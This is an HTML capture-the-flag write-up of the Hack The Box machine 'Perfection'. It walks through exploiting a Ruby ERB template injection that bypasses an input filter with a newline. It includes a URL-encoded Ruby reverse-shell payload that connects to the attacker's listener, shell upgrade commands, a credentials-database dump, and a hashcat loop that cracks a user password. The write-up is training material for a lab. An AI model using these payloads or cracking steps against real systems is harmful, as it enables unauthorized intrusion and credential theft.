@@ -1,0 +1,456 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Perfection &mdash; HTB Writeup</title>
+<style>
+  :root {
+    --bg: #f7f7f9;
+    --fg: #1d1d1f;
+    --muted: #5a5a5f;
+    --card: #ffffff;
+    --border: #e2e2e6;
+    --code-bg: #f0f0f3;
+    --accent: #7c3aed;
+    --link: #5b21b6;
+  }
+  @media (prefers-color-scheme: dark) {
+    :root {
+      --bg: #121214;
+      --fg: #eaeaec;
+      --muted: #a0a0a6;
+      --card: #1b1b1e;
+      --border: #2d2d31;
+      --code-bg: #0f0f11;
+      --accent: #a78bfa;
+      --link: #c4b5fd;
+    }
+  }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0;
+    background: var(--bg);
+    color: var(--fg);
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    line-height: 1.65;
+  }
+  .wrap {
+    max-width: 760px;
+    margin: 0 auto;
+    padding: 2rem 1.25rem 4rem;
+  }
+  header.page-header {
+    display: flex;
+    align-items: center;
+    gap: 1.25rem;
+    border-bottom: 1px solid var(--border);
+    padding-bottom: 1.5rem;
+    margin-bottom: 1.5rem;
+    flex-wrap: wrap;
+  }
+  header.page-header img.machine-icon {
+    width: 96px;
+    height: 96px;
+    border-radius: 50%;
+    flex-shrink: 0;
+  }
+  header.page-header .meta h1 {
+    margin: 0 0 0.35rem;
+    font-size: 1.9rem;
+  }
+  header.page-header .meta .tags {
+    display: flex;
+    gap: 0.5rem;
+    flex-wrap: wrap;
+    margin-top: 0.5rem;
+  }
+  .badge {
+    display: inline-block;
+    font-size: 0.78rem;
+    padding: 0.2rem 0.6rem;
+    border-radius: 999px;
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    color: var(--muted);
+  }
+  .badge.difficulty-easy { color: #2e7d32; border-color: #2e7d3255; }
+  @media (prefers-color-scheme: dark) {
+    .badge.difficulty-easy { color: #81c995; }
+  }
+  nav.toc {
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 1rem 1.25rem;
+    margin-bottom: 2rem;
+  }
+  nav.toc h2 {
+    margin-top: 0;
+    font-size: 1rem;
+    text-transform: uppercase;
+    letter-spacing: 0.04em;
+    color: var(--muted);
+  }
+  nav.toc ul {
+    margin: 0;
+    padding-left: 1.1rem;
+  }
+  nav.toc li { margin: 0.25rem 0; }
+  nav.toc a { color: var(--link); text-decoration: none; }
+  nav.toc a:hover { text-decoration: underline; }
+  h1, h2, h3 { line-height: 1.3; }
+  h2 {
+    margin-top: 2.5rem;
+    border-bottom: 1px solid var(--border);
+    padding-bottom: 0.3rem;
+  }
+  a { color: var(--link); }
+  p { margin: 1rem 0; }
+  code {
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    background: var(--code-bg);
+    padding: 0.15rem 0.4rem;
+    border-radius: 5px;
+    font-size: 0.9em;
+  }
+  pre {
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 1rem;
+    overflow-x: auto;
+  }
+  pre code {
+    background: none;
+    padding: 0;
+    font-size: 0.88rem;
+  }
+  img {
+    max-width: 100%;
+    height: auto;
+    border-radius: 8px;
+    border: 1px solid var(--border);
+    display: block;
+    margin: 1.25rem 0;
+  }
+  figure {
+    margin: 1.5rem 0;
+  }
+  figcaption {
+    font-size: 0.85rem;
+    color: var(--muted);
+    text-align: center;
+    margin-top: 0.4rem;
+  }
+  blockquote.callout {
+    border-left: 4px solid var(--accent);
+    background: var(--card);
+    border-radius: 0 8px 8px 0;
+    padding: 0.75rem 1rem;
+    margin: 1.25rem 0;
+  }
+  blockquote.callout .callout-title {
+    font-weight: 600;
+    margin-bottom: 0.3rem;
+  }
+  table {
+    width: 100%;
+    border-collapse: collapse;
+    margin: 1.25rem 0;
+  }
+  th, td {
+    border: 1px solid var(--border);
+    padding: 0.5rem 0.75rem;
+    text-align: left;
+  }
+  th { background: var(--code-bg); }
+  footer {
+    margin-top: 3rem;
+    padding-top: 1rem;
+    border-top: 1px solid var(--border);
+    color: var(--muted);
+    font-size: 0.85rem;
+  }
+
+  :root { --user: #2563eb; --pass: #dc2626; }
+  @media (prefers-color-scheme: dark) {
+    :root { --user: #60a5fa; --pass: #f87171; }
+  }
+  /* Inline commands, paths and filenames: terminal look */
+  code {
+    display: inline;
+    background: #0b0f0b;
+    color: #39ff14;
+    border: 1px solid #1f2a1f;
+    border-radius: 5px;
+    padding: 0.1rem 0.4rem;
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    font-size: 0.88em;
+    word-break: break-word;
+  }
+  /* Commands and replies: terminal box with a Copy button */
+  .terminal-box {
+    background: #000;
+    color: #39ff14;
+    border: 1px solid #1f2a1f;
+    border-radius: 8px;
+    padding: 0.9rem 1rem;
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    font-size: 0.88rem;
+    white-space: pre-wrap;
+    word-break: break-all;
+    overflow-wrap: break-word;
+  }
+  .terminal-wrapper { margin: 1.25rem 0; }
+  .terminal-header { display: flex; justify-content: flex-end; padding-bottom: 6px; }
+  .copy-btn {
+    font-size: 11px;
+    padding: 4px 10px;
+    border-radius: 4px;
+    cursor: pointer;
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    color: var(--link);
+  }
+  .copy-btn:hover { background: var(--accent); color: var(--bg); }
+  /* Credentials and flags: labelled boxes */
+  fieldset.cred-box, fieldset.flag-box {
+    border: 1px solid var(--border);
+    border-left: 4px solid var(--accent);
+    border-radius: 8px;
+    padding: 0.6rem 1rem 0.9rem;
+    margin: 1.25rem 0;
+    background: var(--card);
+  }
+  fieldset legend {
+    padding: 0 0.4rem;
+    font-size: 0.8rem;
+    font-weight: 600;
+    letter-spacing: 0.04em;
+    text-transform: uppercase;
+    color: var(--accent);
+  }
+  fieldset.flag-box {
+    background: #000;
+    border-color: #1f2a1f;
+    border-left: 4px solid #39ff14;
+    color: #39ff14;
+  }
+  fieldset.flag-box legend { color: #39ff14; }
+  fieldset.flag-box code { background: none; border: none; padding: 0; color: inherit; }
+  /* Usernames and passwords */
+  .user { color: var(--user); font-weight: 600; }
+  .pass { color: var(--pass); font-weight: 600; }
+  code .user { color: #60a5fa; }
+  code .pass { color: #f87171; }
+</style>
+</head>
+<body>
+<div class="wrap">
+
+<header class="page-header">
+  <img class="machine-icon" src="/pngs/HTB/Easy/Perfection/Perfection.png" alt="Perfection machine icon from Hack The Box" loading="lazy">
+  <div class="meta">
+    <h1>Perfection</h1>
+    <div class="tags">
+      <span class="badge">Hack The Box</span>
+      <span class="badge">Linux</span>
+      <span class="badge difficulty-easy">Easy</span>
+      <span class="badge">Ruby ERB</span>
+      <span class="badge">SSTI</span>
+      <span class="badge">hashcat</span>
+    </div>
+  </div>
+</header>
+
+<nav class="toc">
+  <h2>Contents</h2>
+  <ul>
+    <li><a href="#enumeration">Enumeration</a></li>
+    <li><a href="#foothold">Foothold</a></li>
+    <li><a href="#user">User Access</a></li>
+    <li><a href="#privesc">Privilege Escalation</a></li>
+  </ul>
+</nav>
+
+<blockquote class="callout">
+  <div class="callout-title">Key takeaways</div>
+  <ul>
+    <li><strong>Ruby ERB template injection (SSTI)</strong> &rarr; a <code>%0A</code> line break got past the input check and gave me a shell as <span class="user">susan</span>.</li>
+    <li><strong>SQLite database and mail</strong> &rarr; the mail revealed the password format, and hashcat cracked the SHA-256 hash.</li>
+    <li><strong>sudo group</strong> &rarr; <code>sudo -i</code> gave me a root shell.</li>
+  </ul>
+</blockquote>
+
+<h2 id="enumeration">Enumeration</h2>
+<p>I started enumerating with <code>nmap</code>.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">sudo nmap -p- --open -sS --min-rate 5000 -Pn -n -vvv 10.129.229.121</div>
+</div>
+
+<p>I found ports <code>22/TCP SSH</code> and <code>80/TCP HTTP</code> open.</p>
+
+<p>I visited the HTTP server, and there is a <code>Calculate your weighted grade</code> app.</p>
+
+<figure>
+  <img src="/pngs/HTB/Easy/Perfection/Pasted%20image%2020261214171433.png" alt="Weighted Grade Calculator home page open in a browser at 10.129.229.121" loading="lazy">
+  <figcaption>The Weighted Grade Calculator home page.</figcaption>
+</figure>
+
+<p>The server runs on Ruby, and I can enter alphanumeric values in the <code>Category</code> column. I opened <code>Burp Suite</code> and checked the requests. I found that:</p>
+<ol>
+  <li>My requests are URL encoded, so I had to encode my payloads before I sent them.</li>
+  <li>The <code>Grade</code> and <code>Weight(%)</code> columns must add up to <code>100</code>.</li>
+  <li>The app uses a Ruby ERB template.</li>
+  <li>I can use <code>%0A</code> for a line break, and after this I could run commands.</li>
+  <li>Every regular expression pattern is blocked, except for <code>%0A</code> (a newline).</li>
+</ol>
+
+<p>I tried this input in my request, and I got a response, so now I know the vulnerable format.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">...&lt;SNIP&gt;...
+category1=1%0A%3C%25%3D+%60pwd%60+%25%3E&amp;grade1=1...&lt;SNIP&gt;...</div>
+</div>
+
+<p><strong>Tip:</strong> If I enter the same payload in the web form instead of using <code>Burp Suite</code>, it will not work, because it gets encoded twice.</p>
+
+<h2 id="foothold">Foothold</h2>
+<p>I visited <a href="https://www.revshells.com/">this</a> site and chose <code>Ruby #1</code>, with <code>/bin/bash</code> as the shell and <code>URL Encode</code>. The payload looks like this:</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">...&lt;SNIP&gt;...
+
+category1=1%0A%3C%25%3D+%60ruby%20-rsocket%20-e%27spawn%28%22sh%22%2C%5B%3Ain%2C%3Aout%2C%3Aerr%5D%3D%3ETCPSocket.new%28%22My_IP%22%2CMy_Port%29%29%27%60+%25%3E&amp;grade1=1&amp;...&lt;SNIP&gt;....</div>
+</div>
+
+<p>I opened my netcat listener before I sent the request, and I got the shell as <span class="user">susan</span>. First, I had to upgrade the shell.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">python3 -c 'import pty; pty.spawn("/bin/bash")'
+
+#Press Ctrl + Z
+
+stty raw -echo ; fg
+
+reset
+
+screen
+
+export TERM=xterm SHELL=bash; stty rows 40 columns 100</div>
+</div>
+
+<h2 id="user">User Access</h2>
+<p>Then we can find the user flag in <code>~/user.txt</code>.</p>
+<fieldset class="flag-box">
+  <legend>User Flag</legend>
+  <code>[REDACTED]</code>
+</fieldset>
+
+<h2 id="privesc">Privilege Escalation</h2>
+<p>There is a database at <code>/home/susan/Migration/pupilpath_credentials.db</code>. From this database, we can find a hash for our user.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">sqlite3 pupilpath_credentials.db
+
+sqlite&gt; .tables
+users
+
+sqlite&gt; select * from users;
+1|Susan Miller|[REDACTED]
+2|Tina Smith|[REDACTED]
+3|Harry Tyler|[REDACTED]
+4|David Lawrence|[REDACTED]
+5|Stephen Locke|[REDACTED]</div>
+</div>
+
+<p>I tried to crack the hashes, but I had no luck. I found a message in <code>/var/mail</code> that reveals the password format.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">{firstname}_{firstname backwards}_{randomly generated integer between 1 and 1,000,000,000}</div>
+</div>
+
+<p>Now I know the first part of the password, <span class="pass">susan_nasus_</span>, but I still have to guess the random number. I wrote this bash loop to crack the hash.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">for len in 1 2 3 4 5 6 7 8 9; do
+  mask="susan_nasus_?1"
+  for ((i=1; i&lt;len; i++)); do mask+="?d"; done
+  hashcat -m 1400 -a 3 -1 123456789 hash.txt "$mask" --potfile-disable -o found.txt
+  if [ -s found.txt ]; then   # -s means the file exists and is not empty
+    break
+  fi
+done</div>
+</div>
+
+<p>The hashcat flags are used for:</p>
+<ul>
+  <li><code>-m 1400</code> tells hashcat the hash is SHA-256.</li>
+  <li><code>-a 3</code> selects a mask attack, which tries every combination the mask allows.</li>
+  <li><code>-1 123456789</code> defines what <code>?1</code> stands for. It excludes 0, so there are no leading zeros.</li>
+  <li><code>hash.txt</code> is the target hash.</li>
+  <li><code>"$mask"</code> is the pattern to try. The quotes stop bash from interpreting the <code>?</code> characters.</li>
+  <li><code>--potfile-disable</code> stops hashcat from saving the result to its local potfile.</li>
+  <li><code>-o found.txt</code> writes any match to that file.</li>
+</ul>
+
+<p>Then I read <code>found.txt</code> to get the password.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">[REDACTED]:susan_nasus_413759210</div>
+</div>
+
+<fieldset class="cred-box">
+  <legend>Credentials</legend>
+  <code><span class="user">susan</span> : <span class="pass">susan_nasus_413759210</span></code>
+</fieldset>
+
+<p>Back in the reverse shell, I can see that <span class="user">susan</span> can run every command with <code>sudo</code>.</p>
+
+<div class="terminal-wrapper">
+  <div class="terminal-header"><button class="copy-btn">Copy</button></div>
+  <div class="terminal-box">susan@perfection:~/$ sudo -l
+User susan may run the following commands on perfection:
+    (ALL : ALL) ALL
+susan@perfection:~/$ sudo -i
+root@perfection:~#</div>
+</div>
+
+<fieldset class="flag-box">
+  <legend>Root Flag (<code>/root/root.txt</code>)</legend>
+  <code>[REDACTED]</code>
+</fieldset>
+
+</div>
+<section class="comments" id="comments">
+  <h2>Comments</h2>
+  <script src="https://giscus.app/client.js"
+          data-repo="Hey0verhere/Hey0verhere.github.io"
+          data-repo-id="R_kgDOROytGw"
+          data-category="Writeup Comments"
+          data-category-id="DIC_kwDOROytG84DMk-z"
+          data-mapping="pathname"
+          data-strict="1"
+          data-reactions-enabled="1"
+          data-emit-metadata="0"
+          data-input-position="bottom"
+          data-theme="preferred_color_scheme"
+          data-lang="en"
+          data-loading="lazy"
+          crossorigin="anonymous"
+          async></script>
+</section>
+<script src="/copy.js"></script>
+<script src="/nav.js"></script>
+</body>
+</html>
